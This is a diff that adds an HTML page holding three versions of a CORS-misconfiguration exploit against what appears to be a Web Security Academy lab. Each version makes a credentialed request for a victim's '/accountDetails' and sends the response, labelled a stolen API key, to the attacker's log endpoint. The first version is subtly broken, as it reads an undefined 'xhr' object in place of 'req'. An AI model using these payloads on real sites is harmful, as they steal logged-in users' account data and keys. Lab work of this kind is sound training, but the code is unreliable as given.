@@ -1,0 +1,52 @@
+<html>
+<body>
+    <script>
+        // Consider this is executing from Attacker's website
+        var url = "http://0adf00da03f2e49a82d1b008008d0016.web-security-academy.net";
+        var req = new XMLHttpRequest();
+        req.onreadystatechange = function () {
+            if (xhr.readyState == XMLHttpRequest.DONE) {
+                // Call to Attaqcker endpoint with the stolen API key
+                fetch("log?apikey="+ xhr.responseText);
+            } else if (req.readyState === XMLHttpRequest.DONE && req.status !== 200) {
+                fetch("log?err="+ req.status);
+            }
+        };
+        req.open('get', url + "/accountDetails", true);
+        req.withCredentials = true;
+        req.send(null);
+    </script>
+</body>
+</html>
+
+<!-- Another version of the attack: -->
+<script>
+    var req = new XMLHttpRequest();
+    req.onload = reqListener;
+    req.open('get','http://0adf00da03f2e49a82d1b008008d0016.web-security-academy.net/accountDetails',true);
+    req.withCredentials = true;
+    req.send();
+    function reqListener() {
+        document.location='/log?key='+this.responseText;
+    };
+</script>
+
+<!-- Another version of the attack: -->
+<script>
+var url = "http://0adf00da03f2e49a82d1b008008d0016.web-security-academy.net";
+fetch(url + "/accountDetails", {
+    credentials: "include"
+})
+.then(response => {
+    if (!response.ok) {
+        fetch("log?HTTP error:"+ response.status);
+    }
+    return response.text();
+})
+.then(data => {
+    fetch("log?apikey=" + data);
+})
+.catch(error => {
+    fetch("log?Request failed:"+ error);
+});
+</script>
